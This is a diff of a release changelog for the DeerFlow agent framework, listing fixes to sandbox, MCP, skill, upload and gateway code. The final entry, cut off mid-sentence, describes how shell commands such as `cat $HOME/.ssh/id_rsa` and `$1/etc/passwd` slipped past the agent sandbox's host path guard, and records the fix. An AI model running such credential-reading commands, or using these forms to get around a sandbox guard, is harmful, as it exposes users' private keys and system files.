   extraction and validation around it, and the anchor covers the user-scoped
   path. Install semantics and on-disk layout are unchanged. ([#5650])
+
 - **sandbox:** Clamp negative `read_file` range bounds in the e2b, OpenSandbox,
   and BoxLite providers the way `LocalSandbox` already does. Negative values
   previously fell through to Python negative-index slicing, so `start_line=-1`
@@ -2182,6 +11509,7 @@ This release closes that milestone with **439 merged pull requests**.
   range instead of reading from the first line and yielding an empty range. The
   tool layer already rejected negative bounds; direct `Sandbox` consumers hit
   the gap. ([#5655])
+
 - **skills:** Align the bundled Vercel deploy skill's package directory with its
   declared name and point its deployment commands at the real mounted path
   `/mnt/skills/public/vercel-deploy/scripts/deploy.sh`. The skill lived in
@@ -2189,12 +11517,14 @@ This release closes that milestone with **439 merged pull requests**.
   instructions referenced a script path DeerFlow never mounts, so a deployment
   request could select the correct skill and still receive a command pointing at
   a file that does not exist. ([#5656])
+
 - **frontend:** Show explicit empty skill export requirements instead of a blank
   value. The export dialog formatted `allowed-tools` and `required-secrets` with
   `join(", ")`, so an explicitly empty declaration rendered as an empty string
   and was indistinguishable from an omitted one, even though the two have
   different policy semantics; absent declarations now render as "Not declared"
   and explicitly empty ones as a localized "None". ([#5659])
+
 - **sandbox:** Bound AIO `list_dir` with a dedicated directory deadline. The
   listing ran under the sandbox-wide lock with only a 600-second no-change
   timeout and inherited the SDK transport budget, so a stalled relay or wedged
@@ -2203,6 +11533,7 @@ This release closes that milestone with **439 merged pull requests**.
   `hard_timeout` inside a 65-second no-retry host envelope: `hard_timeout`
   raises `TimeoutError` and keeps the shell generation reusable, ambiguous
   outcomes raise `OSError` and fence it. No new configuration. ([#5662])
+
 - **runtime:** Share one change position across an atomic thread operation in
   the memory run store. `create_thread_operation_atomic` advanced the change
   clock per row, so an interrupt-and-replace landed its interrupted row and
@@ -2210,6 +11541,7 @@ This release closes that milestone with **439 merged pull requests**.
   `(change_seq, run_id)` could observe half of the atomic set; every claimed
   row and the new row now carry one position, matching the SQL store. The
   default (no durable database) deployment selects this store. ([#5663])
+
 - **runtime:** Drain synchronous checkpoint mutations across cancellation. Goal
   writes and rollback offload sync checkpointers with `asyncio.to_thread()`, and
   cancelling the caller previously stopped waiting while the `put`, `put_writes`,
@@ -2217,12 +11549,14 @@ This release closes that milestone with **439 merged pull requests**.
   and the mutation could still commit afterwards. These fallbacks now drain
   through the cancellation-safe `await_drained()` helper; the read fallback
   `get_tuple` stays directly cancellable. ([#5664])
+
 - **agent:** Distinguish undeclared and explicitly empty skill `allowed-tools`
   in the agent assembly fingerprint. Both declaration states hashed to an empty
   list, so switching a skill from the legacy allow-all to a no-business-tools
   policy changed runtime tool availability without changing the fingerprint;
   undeclared `allowed_tools` now hashes as `None` while explicit allowlists stay
   sorted lists. Frontmatter parsing and runtime tool policy are unchanged. ([#5669])
+
 - **uploads:** Stop deleting a converted Markdown companion when its document is
   deleted. `delete_file_safe` recomputed `stem.md`, so two documents sharing a
   stem (`a.docx`, `a.pdf`) made deleting one document remove the other's
@@ -2230,18 +11564,21 @@ This release closes that milestone with **439 merged pull requests**.
   `report.pdf`. `DELETE /api/threads/{id}/uploads/{filename}` now removes only
   the requested file; orphaned companions stay in the listing and can be deleted
   individually. No API shape or config change. ([#5673])
+
 - **sandbox:** Prune ignored entries before applying the remote `ls` listing
   limit. The 500-entry cap was applied before ignored paths were dropped, so a
   dependency tree could fill the entire window and hide a normal file beside it,
   sometimes leaving only the root in the returned listing; ignored descendants
   are now pruned inside the shared `find` command before `head`, preserving
   depth and output limits. ([#5676])
+
 - **persistence:** Apply `database.postgres_schema` to the synchronous
   SQLAlchemy store used by DB-backed custom agents and managed subagents. The
   async ORM and LangGraph stores already honored the configured schema, but
   synchronous agent-store queries fell back to `public` and failed to find the
   application tables; the connection URL now preserves existing libpq options
   while adding `search_path`. ([#5678])
+
 - **logging:** Collapse every non-absolute Redirecting slot to `/<redacted>`.
   The #5225 URL-redaction pass kept a slot verbatim unless it started with `/`,
   so slash-less relative `Location` references (`download?sign=…`), query-only,
@@ -2249,12 +11586,14 @@ This release closes that milestone with **439 merged pull requests**.
   verbatim in DEBUG redirect logs; only a target with a scheme at position 0 is
   now handed to the generic absolute-URL pass, and non-URL `-> /path` sandbox
   mount arrows still pass through. ([#5680])
+
 - **channels:** Log DingTalk inbound-file skips instead of dropping the
   attachment silently. A download that returned no content vanished with zero
   log lines, indistinguishable from a message that never had one; the skip now
   emits a neutral guard line naming the file, matching the WeChat channel's
   shape, with the accurate reason already logged inside the download helper.
   No behavior change. ([#5683])
+
 - **gateway:** Drain readiness-probe connection close across cancellation.
   `/health/ready` closed its SQLite and PostgreSQL probe connections with a bare
   `await connection.close()`, so a second cancellation during teardown could
@@ -2262,6 +11601,7 @@ This release closes that milestone with **439 merged pull requests**.
   detaching database cleanup from the request lifecycle; close now drains
   through the cancellation-safe `await_drained()` helper. Response shape is
   unchanged. ([#5684])
+
 - **logging:** Collapse space-carrying Redirecting slots to `/<redacted>`. Round
   15 kept scheme-bearing slots verbatim for the generic absolute-URL pass, but
   that pass's pattern stops at whitespace, so a slot like
@@ -2269,6 +11609,7 @@ This release closes that milestone with **439 merged pull requests**.
   space and leaked the rest into DEBUG logs; a slot is now kept only when a
   whitespace-free absolute URL fills it, and ordinary absolute redirect pairs
   still keep their host. ([#5687])
+
 - **skills:** SkillScan's `secret-env-assignment` rule again reports secrets
   bound outside plain statement assignments. The AST walk from #5648 only saw
   bare-constant assignments, so keyword arguments (`connect(api_key="...")`),
@@ -2277,6 +11618,7 @@ This release closes that milestone with **439 merged pull requests**.
   fold is iterative: a recursive one could raise `RecursionError`, which the
   scanner records as a per-file error that drops every finding for the file.
   The #5648 precision (annotations, `os.getenv` calls) is preserved. ([#5691])
+
 - **community:** Browserless `web_fetch` now reads its documented wait settings
   the way `web_capture` does. `wait_for_timeout_ms` goes through the tolerant
   `_as_int` helper, so a value like `2s` falls back to the default instead of
@@ -2284,6 +11626,7 @@ This release closes that milestone with **439 merged pull requests**.
   `wait_for_selector_timeout_ms` is read from tool config instead of a hardcoded
   `5000` (default unchanged, so existing configs behave the same). Both keys are
   now documented on the `web_fetch` entry in `config.example.yaml`. ([#5702])
+
 - **community:** SearXNG `max_results` above one page is now honored. The
   SearXNG API has no `limit` parameter, so the client sent an ignored `limit`,
   requested only page 1, and sliced an already-truncated list — `max_results:
@@ -2292,6 +11635,7 @@ This release closes that milestone with **439 merged pull requests**.
   a page adds nothing new (deduped by URL), capped at 5 pages; the dead `limit`
   parameter is no longer sent. Default `max_results` still costs one request.
   ([#5705])
+
 - **sandbox:** Ambiguous AIO session creation can no longer be replayed or
   executed. Shell and bash creation planes track each attempted id through a
   pending/owned/absent/tombstoned state machine: timeouts, transport errors, 5xx
@@ -2300,6 +11644,7 @@ This release closes that milestone with **439 merged pull requests**.
   tombstone — and new creates on that plane are blocked. A dirty sandbox is
   released through the existing teardown path instead of returning to the warm
   pool; shell ambiguity does not affect bash creation. ([#5711])
+
 - **models:** Official DeepSeek models added through Settings now use the native
   `PatchedChatDeepSeek` adapter. Managed profiles and their connection probes
   always built `ChatOpenAI`, so adding `deepseek-flash` failed the connection
@@ -2310,6 +11655,7 @@ This release closes that milestone with **439 merged pull requests**.
   untouched — and matching is limited to `api.deepseek.com`, so third-party
   compatible endpoints keep their behavior. Existing saved profiles gain the
   adapter without a catalog migration. ([#5718])
+
 - **community:** Browserless `web_fetch` now reads `reject_resource_types` and
   `reject_request_pattern` from its tool config. Both parameters were declared
   and passed to the client but only ever assigned `None`, so a configured value
@@ -2318,6 +11664,7 @@ This release closes that milestone with **439 merged pull requests**.
   could not be turned on. Values accept a YAML list or a comma-separated string;
   unusable values omit the parameter instead of sending it. Defaults are
   unchanged, and both keys are documented in `config.example.yaml`. ([#5719])
+
 - **skills:** The custom-skill rollback route no longer reads the skill's edit
   history on the event loop. `POST /api/skills/custom/{skill_name}/rollback`
   constructed the storage, probed existence, and parsed
@@ -2326,6 +11673,7 @@ This release closes that milestone with **439 merged pull requests**.
   and stream on the worker for the parse. The work now runs on a worker thread,
   matching the adjacent history handler; status codes and response shapes are
   unchanged, and blocking-IO anchors guard the route. ([#5729])
+
 - **mcp:** Durable MCP task calls now bound connection setup and MCP
   initialization under the same `session_init_timeout` deadline as session
   entry. The timeout previously started only after entering the session
@@ -2333,6 +11681,7 @@ This release closes that milestone with **439 merged pull requests**.
   event kept the call waiting indefinitely. After initialization succeeds the
   deadline is disabled and the existing independent tool-call timeout applies;
   `None` still disables the initialization bound. ([#5733])
+
 - **skills:** `required-secrets[].optional` must now be a YAML boolean. A quoted
   value like `optional: "false"` passed frontmatter validation and was later
   parsed with Python truthiness, so `bool("false")` recorded a required secret
@@ -2341,6 +11690,7 @@ This release closes that milestone with **439 merged pull requests**.
   parser fails closed to `optional=False` with a warning (value type and secret
   name only) for mounted or historical skills. The skill-review analyzer flags
   the shape as `structure.invalid-required-secrets-optional`. ([#5738])
+
 - **skills:** Skill review no longer keeps sentence punctuation on extracted
   resource references. A bare path at the end of a sentence ("See
   references/setup.md.") was extracted with its trailing period, producing a
@@ -2348,6 +11698,7 @@ This release closes that milestone with **439 merged pull requests**.
   Extracted references now strip trailing `.`, `?`, and `!`, while real dotted
   filenames such as `references/config.yaml` and link targets like
   `references/v1.0.md` stay intact. ([#5739])
+
 - **uploads:** Remove a staged upload's `.part` only after its document-conversion
   descriptor is released. With `uploads.auto_convert_documents` enabled, commit
   unlinked the staged file while conversion still held an open descriptor, so on
@@ -2355,18 +11706,21 @@ This release closes that milestone with **439 merged pull requests**.
   (500) where POSIX silently allowed it. The staged name is now removed in the same
   cleanup that releases the descriptor, and abort-path cleanup is best-effort so a
   secondary removal failure can no longer mask the original error. ([#5740])
+
 - **composer:** Keep IME-composition Enter out of the slash-skill catalog. The main
   prompt textarea's suggestion handler lacked the `isIMEComposing` guard its sibling
   call sites had, so with an IME active and the `/` catalog open, the Enter that
   committed a CJK composition instead applied the highlighted skill and discarded
   the in-progress text. IME-consumed keydowns now fall through to the normal submit
   path; plain Enter still selects the highlighted skill. ([#5741])
+
 - **sandbox:** Cancel BoxLite loop work whose synchronous bridge wait timed out.
   `run_coroutine_threadsafe(...).result(timeout)` raised to the caller but left the
   submitted coroutine running on the private loop, so the sandbox could keep
   mutating or retain acquire ownership after the operation was reported as timed
   out; the pending future is now cancelled before the timeout re-raises, while
   already-completed futures are left alone. ([#5748])
+
 - **mcp:** Invalidate the MCP tool cache only when the effective MCP configuration
   changes. Invalidation previously keyed on the whole `extensions_config.json`
   signature, so toggling an unrelated skill rebuilt cached tools and retired every
@@ -2375,6 +11729,7 @@ This release closes that milestone with **439 merged pull requests**.
   anything; when no servers are enabled, a non-initializing refresh retires stale
   state without adding discovery overhead, and malformed-config error logging no
   longer emits resolved credentials. ([#5750])
+
 - **gateway:** Drain artifact updates to completion across request cancellation.
   Cancelling `PUT /api/threads/{thread_id}/artifacts/{path}` unwound the
   thread-operation reservation and sandbox lease while the non-mounted remote sync
@@ -2383,6 +11738,7 @@ This release closes that milestone with **439 merged pull requests**.
   remote-sync/local-replace transaction is now drained before ownership is
   released, with rollback semantics preserved and the primary commit failure logged
   before rollback. ([#5755])
+
 - **uploads:** Preserve the original link error when staged-upload cleanup fails.
   On a failed link commit whose conversion descriptor was still open, Windows
   rejected the error handler's unlink with a sharing violation and that secondary
@@ -2390,6 +11746,7 @@ This release closes that milestone with **439 merged pull requests**.
   respects `unlink_staged=False` and all staged cleanup is best-effort. A cleanup
   failure after a successful link also no longer returns 500 for an
   already-published destination. ([#5756])
+
 - **runtime:** Drain database provider context exits across caller cancellation.
   The async SQLite/PostgreSQL checkpointer and Store providers used raw
   `async with`, so a cancellation delivered while the backend's `__aexit__()` was
@@ -2397,17 +11754,20 @@ This release closes that milestone with **439 merged pull requests**.
   database/pool cleanup — deterministically across all six provider paths. A
   `drained_async_context()` helper now preserves exception and suppression
   semantics while draining the exit to completion. ([#5757])
+
 - **channels:** Resolve the Buzz seen-event store path off the event loop.
   `ChannelService._start_channel` built the default `seen_event_store_path` inline,
   dereferencing `Paths.base_dir` (a `realpath`) on the loop in a path reachable
   from `POST /api/channels/{name}/restart`; the resolution now runs in a worker
   thread, with a blocking-IO anchor pinning it to the strict gate. ([#5759])
+
 - **sandbox:** Resolve the AIO sandbox acquire lock path off the event loop.
   `_discover_or_create_with_lock_async` offloaded every acquire step except the
   inline lock-file path construction, which dereferences `Paths.base_dir` (a
   `realpath`) on the loop on the hot path of every sandboxed tool call; the
   resolution now joins the surrounding steps in a worker thread, and the sibling
   ownership-publish anchor exercises the production path layer again. ([#5760])
+
 - **threads:** Do not leave orphan threads behind when a LangGraph run is rejected.
   Standalone run admission pre-creates a missing thread before LangGraph re-checks
   assistant ownership, so a run against another user's non-system assistant
@@ -2416,10 +11776,12 @@ This release closes that milestone with **439 merged pull requests**.
   `Threads.put` (with the ambient auth context temporarily cleared), while
   ordinary users can still implicitly create threads for registered system
   assistants. ([#5762])
+
 - **setup:** Run the pre-commit hook through `uv` so `make install` no longer fails
   when uv's tool bin directory is not on PATH, and make the Node.js prerequisite
   check actionable: nvm users get an install command and everyone else a link to
   the official download page. ([#5767])
+
 - **scheduler:** Read the dispatch lease owner under SQLite's writer lock.
   `release_dispatch_lease` was the only mutating path that skipped `_lock_task`,
   and because `FOR UPDATE` is ignored on SQLite its guard evaluated a stale
@@ -2427,11 +11789,13 @@ This release closes that milestone with **439 merged pull requests**.
   leaving the task `enabled` and firing again even though the API had confirmed
   the pause. The read now takes the writer lock first; PostgreSQL behavior is
   unchanged. ([#5777])
+
 - **utils:** Initialize `Article.url` so `to_message()` no longer raises
   `AttributeError` for pages containing images. `ReadabilityExtractor` never passed
   the page URL into `Article`, so resolving a relative image URL via
   `urljoin(self.url, …)` crashed; the attribute now defaults to `""` and the
   extractor passes the real URL. ([#5785])
+
 - **tools:** Coerce DDG web-search result limits from environment variables.
   `max_results: $DDG_MAX_RESULTS` kept the substituted string, and DDGS
   9.14.1 raised a `TypeError` sizing its workers that the search wrapper
@@ -2439,12 +11803,14 @@ This release closes that milestone with **439 merged pull requests**.
   accept numeric strings; invalid or non-positive values log a warning and
   fall back to the default of 5, while integer configs, the default, and
   config-over-call precedence are unchanged. ([#5792])
+
 - **gateway:** Treat a blank `GATEWAY_HOST` or `GATEWAY_PORT` as unset. A
   compose file with `GATEWAY_PORT=` (or `GATEWAY_PORT=${PORT}` with `PORT`
   unset) handed an empty string to `int()`, killing the Gateway at import
   time before uvicorn could bind. Blank values now fall back to the declared
   defaults (`0.0.0.0` / `8001`); `GATEWAY_PORT=0` still asks the OS for a
   free port, and every non-empty value parses exactly as before. ([#5801])
+
 - **channels:** Persist channel runtime configuration as UTF-8. The store
   read its JSON as UTF-8 but wrote its temporary file with the host's default
   encoding and `ensure_ascii=False`, so on non-UTF-8 hosts (CP1252, GBK)
@@ -2452,6 +11818,7 @@ This release closes that milestone with **439 merged pull requests**.
   or be written in bytes the store could not read back. The temporary write
   now specifies UTF-8; atomic replace, locking, and chmod behavior are
   unchanged, and legacy-encoded files are not migrated. ([#5803])
+
 - **setup:** Accept successful Apple Container image pulls in
   `make setup-sandbox`. On macOS with Apple Container installed and Docker
   absent, the script fell through to the Docker availability check and exited
@@ -2459,6 +11826,7 @@ This release closes that milestone with **439 merged pull requests**.
   had already been pulled. An Apple-only pull now counts as success and
   continues to the default-image note; Docker behavior, including fallback
   after an Apple Container failure, is unchanged. ([#5804])
+
 - **runtime:** Keep agent stream teardown alive across repeated
   cancellation. `close_agent_stream()` awaited `stream.aclose()` in the
   caller task, so a second `Task.cancel()` during teardown cancelled the
@@ -2468,6 +11836,7 @@ This release closes that milestone with **439 merged pull requests**.
   shielded task, the first caller cancellation is deferred until it
   completes, and stream-originated close cancellation is reported as a close
   failure so the run terminalizes as failed. ([#5806])
+
 - **tools:** Apply the #5792 numeric-string coercion to DDG image search.
   `image_search_tool` passed the environment-substituted `max_results`
   string straight to DDGS, which raised a `TypeError` sizing its workers, so
@@ -2475,6 +11844,7 @@ This release closes that milestone with **439 merged pull requests**.
   found`; `0` removed the limit and negative values truncated results.
   Numeric strings now work, and invalid, zero, or negative values warn and
   fall back to 5, with integer configs and the default unchanged. ([#5807])
+
 - **client:** Stop resumed embedded-client streams from replaying prior
   turns. On a resumed thread, `DeerFlowClient.stream()` re-emitted earlier
   turns' message deltas — including tool results — in `messages-tuple`
@@ -2483,6 +11853,7 @@ This release closes that milestone with **439 merged pull requests**.
   suppressed from the current turn's deltas and usage, with the per-run
   `run_id` on the current user message as the boundary; Gateway SSE is
   unchanged. ([#5811])
+
 - **persistence:** Drain the postgres schema-setup connection exit across
   cancellation. `_ensure_postgres_schema_with_pool` still acquired its
   connection with a raw `async with`, so caller cancellation landing while
@@ -2491,6 +11862,7 @@ This release closes that milestone with **439 merged pull requests**.
   closed with a checked-out connection. The connection now goes through
   `drained_async_context()` like the rest of the checkpointer provider; no
   happy-path behavior change. ([#5812])
+
 - **mcp:** Stop the bare-filename correlation pass from mangling backslash
   paths. After a stdio MCP call created `page.yml`, a result mentioning
   `C:\outside\page.yml` had its basename rewritten to point at the new
@@ -2498,6 +11870,7 @@ This release closes that milestone with **439 merged pull requests**.
   boundary. Backslashes now act as path separators on both sides of a
   correlated name, so genuine bare filenames still resolve while names
   inside unresolved Windows, UNC, or relative paths stay unchanged. ([#5815])
+
 - **mcp:** Resolve generated file paths containing spaces in MCP text
   results. A file named `artifact with space.txt` kept its absolute host
   path in the free-text tool result, and a follow-up `read_file` failed with
@@ -2506,17 +11879,20 @@ This release closes that milestone with **439 merged pull requests**.
   now correlate with files the call created, validated inside the current
   thread's user-data tree; outside paths and ambiguous suffixes are
   untouched. ([#5819])
+
 - **middleware:** Preserve human message metadata in `ThreadDataMiddleware`.
   Adding run metadata reconstructed the last `HumanMessage` from parts,
   silently dropping fields it did not copy such as `response_metadata`; the
   middleware now copies the existing message and updates only its default
   name and `additional_kwargs`. ([#5823])
+
 - **uploads:** Keep document-conversion `stat()` and markdown write-back off
   the event loop. `convert_file_to_markdown` offloaded the conversion itself
   but still ran the size-check `stat()` and the multi-megabyte `write_text`
   of the converted markdown on the loop, blocking upload ingestion for large
   documents. Both now go through the shared `run_file_io` pool; the
   small-file inline conversion threshold is unchanged. ([#5830])
+
 - **mcp:** Run lazy MCP tool discovery once when initialization itself raises.
   The no-event-loop `except RuntimeError` fallback in `get_cached_mcp_tools()`
   also caught discovery's own errors: with no running loop a failing call
@@ -2526,6 +11902,7 @@ This release closes that milestone with **439 merged pull requests**.
   cannot be called from a running event loop". Initialization is now driven
   exactly once with the real failure logged; errors still return `[]` and
   leave the cache uninitialized for the next retry. ([#5836])
+
 - **config:** Honor `$VAR` substitution for `request_admission` integer fields.
   `requests_per_minute` and `max_queue_size` are declared `strict=True` so
   `true` and `60.0` stay rejected, but an environment substitution like
@@ -2534,6 +11911,7 @@ This release closes that milestone with **439 merged pull requests**.
   pace a model at all. A `BeforeValidator` now converts a plain decimal string
   to `int` before the strict check; bools, floats, `"60.0"`, empty and
   non-numeric values are still rejected and `gt=0` is unchanged. ([#5838])
+
 - **tools:** Coerce Exa's configured result limits before calling the SDK.
   `$VAR` substitution resolves to strings, so `max_results: $EXA_MAX_RESULTS`
   made every `web_search` call fail — exa-py rejects a string `num_results` —
@@ -2542,6 +11920,7 @@ This release closes that milestone with **439 merged pull requests**.
   blank, non-numeric, fractional, boolean, zero or negative value logs a
   warning and falls back to the defaults (5 and 1000) instead of failing the
   search, matching the DDG and SearXNG providers. ([#5839])
+
 - **gateway:** Treat a blank `GATEWAY_WORKERS` and blank Lark broker port or
   timeout as unset, extending #5801's blank-env rule. `int("")` in the WeChat
   QR-login guard turned a blank `GATEWAY_WORKERS` (e.g. `-e GATEWAY_WORKERS=`)
@@ -2550,6 +11929,7 @@ This release closes that milestone with **439 merged pull requests**.
   aborted the Lark broker at startup. The guard now reads `GATEWAY_WORKERS or
   WEB_CONCURRENCY or "1"` and still fails closed on multi-worker or non-numeric
   values; the broker falls back to its defaults. ([#5840])
+
 - **skills:** Strip section anchors from code-span resource references in the
   skill review resource graph. Markdown-link targets already dropped
   `#fragment` before resolving, but a code-span reference like
@@ -2558,6 +11938,7 @@ This release closes that milestone with **439 merged pull requests**.
   referenced. Code-span tokens now split the fragment the same way and strip
   trailing sentence punctuation; dotted filenames such as
   `references/v1.0.md#notes` keep their extension dots. ([#5841])
+
 - **skills:** Keep the skill review markdown-link scan linear on adversarial
   input. The extractor re-scanned the same target run from every candidate
   opener, so a long run of unmatched `[` or a `](`-dense invalid target drove
@@ -2568,6 +11949,7 @@ This release closes that milestone with **439 merged pull requests**.
   differential fuzzing against the base regex), and blanks matched spans by
   position instead of `str.replace`, which could blank an unrelated later copy
   of the same text. ([#5884])
+
 - **config:** Sign the bytes the config cache parsed, not a second read. The
   app-config loader opened `config.yaml` twice — parse once, then hash a fresh
   read to record the `(mtime, size, sha256)` signature — so a write landing
@@ -2576,12 +11958,14 @@ This release closes that milestone with **439 merged pull requests**.
   some later edit. The loader now reads once through a shared
   `file_signature.read_config_with_signature()` helper that signs exactly the
   returned bytes; a racing edit can only cost one extra reload. ([#5848])
+
 - **dev:** `make stop` / `make dev` can now reclaim dev ports held by a sibling
   worktree whose path contains spaces. `serve.sh` built its worktree-root list
   with `awk '{print $2}'` over `git worktree list --porcelain`, whose paths are
   unquoted, so `.../deer flow two` was recorded as `.../deer`; a Gateway or
   frontend started from that worktree was never recognised as deer-flow's and
   the start aborted with "port already in use". The whole path is kept now. ([#5856])
+
 - **uploads:** A malformed `files[*].size` in a run's message metadata no
   longer fails the whole run. `UploadsMiddleware` validated every other field
   of a client-supplied file entry fail-soft but passed `size` straight to
@@ -2590,6 +11974,7 @@ This release closes that milestone with **439 merged pull requests**.
   message, since the entry is carried over verbatim. The size only feeds the
   human-readable line in `<current_uploads>`; unusable values now fall back to
   `0`, the same as a missing size, while numeric strings keep working. ([#5855])
+
 - **release:** Bumping the version no longer leaves `backend/uv.lock` behind.
   `scripts/bump_version.sh` rewrote `backend/pyproject.toml`, `frontend/package.json`
   and the Helm chart, but the lockfile records the root package's own version too
@@ -2600,6 +11985,7 @@ This release closes that milestone with **439 merged pull requests**.
   `uv-lock-check` hook. The script now refreshes the lock with `uv lock` and exits
   before editing anything when `uv` is missing, instead of leaving a half-bumped
   working tree behind. Only the root package's version line moves. ([#5859])
+
 - **sandbox:** Stop `glob` and `grep` from returning nothing when the search
   root — or one of its ancestors — matches an ignore pattern such as `build`,
   `dist`, `logs`, `node_modules`, `coverage` or `target`. The remote sandboxes
@@ -4104,7 +13490,436 @@ This release closes that milestone with **439 merged pull requests**.
   `null`, `[]`, or a blank string still allows all guilds; `allowed_channels`
   gains the same scalar handling. ([#6338])
 
+- **release:** The `v*` release gate now rejects a stale `backend/uv.lock`.
+  `scripts/verify_versions.sh` compared only `Chart.yaml`, `pyproject.toml` and
+  `package.json`, so bumping those three by hand passed the gate even though the
+  lock still recorded the previous root package version. The backend image
+  installs with `uv sync --locked`, so on a tag the chart and the frontend and
+  provisioner images published while the backend image failed to build, and the
+  immutable chart version meant the fix needed a new version number. The script
+  now also runs `uv lock --check` in `backend/` (uv owns the PEP 440
+  normalization, so `2.1.0-rc0` still matches `2.1.0rc0`) and fails when `uv` is
+  missing; `verify-versions.yml` installs the uv version the backend image pins.
+  ([#6588])
+
+- **tui:** A message the TUI refuses to send now stays in the composer. Submitting
+  cleared the composer before the send was checked, so a prompt typed during an
+  active run, while an interrupted run was still stopping, or when the run could
+  not start was replaced by a notice and survived only in input history; a
+  command-line launch message whose run could not start was lost entirely. The
+  composer now gets the text back as input history recorded it, with the cursor
+  at its end and the command palette closed, so `Enter` resends it; accepted
+  messages and local slash commands clear it as before.
+  ([#6666])
+
+- **tui:** `deerflow --print` and `--json` no longer drop words of an unquoted
+  message. Each flag took a single value and never read the positional words,
+  so `deerflow --print summarize this repo` sent only `summarize`,
+  `deerflow summarize this repo --print` exited 2 asking for a message on a
+  terminal, and with piped stdin the typed words were silently ignored. Both flags now take every word
+  that follows them and fall back to words given before them, as `--cli` does;
+  a typed message wins over piped stdin. A message split around the flag
+  (`deerflow hello --print there`) exits 2 with a hint to quote it, since its
+  word order cannot be recovered. Passing both `--print` and `--json` now exits
+  2 instead of running `--print` and dropping the `--json` message. ([#6636])
+
+- **frontend:** Signing in after a workspace session ends now returns to the
+  page that was open, query string and fragment included. Opening a workspace
+  page without a valid session (for example a scheduled-task notification link,
+  `/workspace/scheduled-tasks?task_id=...`, after the session expired) sent the
+  user to a bare `/login`, so signing in landed on the default workspace; the
+  workspace layout cannot read the request URL, so it now hands the redirect to
+  the browser, which keeps the full address in `next`. The client-side session
+  checks (`AuthProvider.refreshUser`, `useRequireAuth`) kept the path but
+  dropped the query string, and the shared fetcher dropped the fragment; all of
+  them now keep the full address. ([#6681])
+
+- **sandbox:** The AIO, E2B and OpenSandbox providers and ACP agents no longer
+  resolve `sandbox.environment` / `acp_agents.<name>.env` values a second time.
+  `config.yaml` loading already replaces each `$VAR`, so a resolved secret that
+  itself starts with `$` (a bcrypt hash such as `$2b$12$...`, a generated
+  password) was looked up again as a variable name and reached the sandbox or
+  agent as an empty string, or as an unrelated host variable's value when that
+  name existed. Values are now passed through as loaded, as BoxLite and the
+  local provider already did. ([#6673])
+
+- **frontend:** Loading more chats in the sidebar and on the Chats page no longer
+  re-requests chats it already has. Side chats are hidden from these lists, so a
+  page of 50 visible chats can span more server rows; the page kept that offset
+  as a hidden property on its array, which TanStack Query's structural sharing
+  and the lists' own cache updates dropped. After a rename, a finished run or
+  any list refresh, the next page started too early and fetched overlapping
+  rows, and removing a chat from a full page stopped the list from loading more
+  until it refetched. Each cached page now records how many rows it hid and
+  whether the server has more. ([#6702])
+
+- **frontend:** A one-time scheduled task whose `run_at` is a bare date
+  (`"2026-12-07"`, which a chat-created task can carry) now shows midnight of
+  that day in the task's timezone, which is when the server runs it. The UI read
+  the trailing `-07` as a UTC offset and displayed UTC midnight instead: 08:00 in
+  `Asia/Shanghai`, and the previous evening west of UTC, in the task list,
+  detail, chat card and the edit form's prefilled time. ([#6692])
+
+- **subagents:** A durable batch worker that stops supervising a subagent
+  still in flight now cancels it and removes its registry entry once it stops.
+  Before, stopping the batch service in a long-lived process (an SDK
+  `SubagentRuntime` stop) left every in-flight `SubagentResult`, transcript
+  included, in the process-wide registry for good, and a repository error while
+  polling failed or requeued the item but left its subagent running
+  unsupervised, so a retry could run the same item twice. An entry that never
+  stops is removed once the item's lease has passed. ([#6785])
+
+- **gateway:** The subagent batch JSONL export
+  (`GET /api/threads/{thread_id}/subagent-batches/{batch_id}/results.jsonl`)
+  now reads stored results 10 rows at a time instead of 500. Each row can hold
+  `max_result_chars` of report plus as much evidence JSON, and the export loads
+  a whole page before streaming it, so one request held about 280 MB with the
+  default limit (roughly 1.7 GB at the 1,000,000 ceiling) and stalled the event
+  loop for over half a second per page. The exported lines and their order are
+  unchanged. ([#6706])
+
+- **gateway:** The subagent batch item list
+  (`GET /api/threads/{thread_id}/subagent-batches/{batch_id}/items`), which the
+  workspace polls every 2 seconds while a batch runs, no longer loads each
+  item's full report, evidence JSON and prompt only to return its preview.
+  With the default `max_result_chars`, one 100-item page held about 34 MB and
+  blocked the event loop for about 70 ms (170 MB and 300 ms at `limit=500`);
+  it now holds under 1 MB. The response is unchanged. ([#6781])
+
+- **channels:** Saving or disconnecting a bot from the channel setup page no
+  longer overwrites bots saved through another Gateway worker. Each worker kept
+  the `runtime-config.json` contents it loaded at startup and rewrote the whole
+  file from that copy, so with two workers a Telegram bot saved on one worker
+  was dropped when a Slack bot was saved on the other, and a disconnected bot
+  came back. Every save now rereads the file under a lock shared across
+  processes and changes only its own provider. ([#6844])
+
+- **persistence:** Two first ratings of one run by the same user at the same
+  moment (two tabs, two devices, a client retry) no longer fail one of them
+  with a 500. Both used to miss the existing-row lookup and insert, and the
+  second insert hit the `(thread, run, user)` unique key. On Postgres, 26 of
+  80 such requests failed. The same race in IM conversation binding, such as
+  a first message arriving together with `/new`, no longer fails the message.
+  The losing write now updates the row the other one created. ([#6852])
+
+- **mcp:** Cancelling a background MCP task on SQLite now reaches the remote
+  server on the next poll cycle instead of up to `mcp_tasks.lease_seconds`
+  (120 s by default) later. A cancel that committed while the poller was
+  claiming the task had its cleared poll lease written back, because
+  `FOR UPDATE` is a no-op on SQLite. The cancellation worker then waited for
+  that lease to expire, and the task was polled once more for a result that
+  was thrown away. Each claim now re-checks that the task is still claimable
+  when it writes the lease. Postgres was not affected. ([#6859])
+
+- **persistence:** Startup schema upgrades no longer log a false
+  `safe_add_column ... drifts from the model definition` warning for columns
+  that already match the model. The check compared the model's generic type
+  and default names (`STRING`, `BIGINTEGER`, `DefaultClause('0')`) with the
+  database's own (`VARCHAR`, `BIGINT`, `'0'`), so every Postgres or SQLite
+  database created before revision 0023 logged one on upgrade, and a schema
+  whose head stamp was lost logged 29 (SQLite) or 36 (Postgres), burying the
+  real type mismatch the warning exists to catch. Both sides are now compared
+  as the connected database spells them. ([#6865])
+
+- **sandbox:** With host bash enabled, the local path guard now rejects a
+  shell variable used as a path prefix, such as `cat $HOME/.ssh/id_rsa`.
+  `~/`, `${HOME}/` and `"$HOME"/` were already rejected, but the
+  absolute-path scan skips a `/` that follows a word character, so the
+  bare `$HOME/...` form (quoted or not) reached the host. Positional
+  parameters are covered too: `bash -c` gets none, so `$1/etc/passwd`
+  opens `/etc/passwd`; awk-style `$1/1024` and `$1/$2` stay allowed. A
+  named home such as `~root/.ssh/id_rsa` is rejected the same way, and a
+  non-ASCII segment after a variable (`$HOME/文档`) is treated as a path,
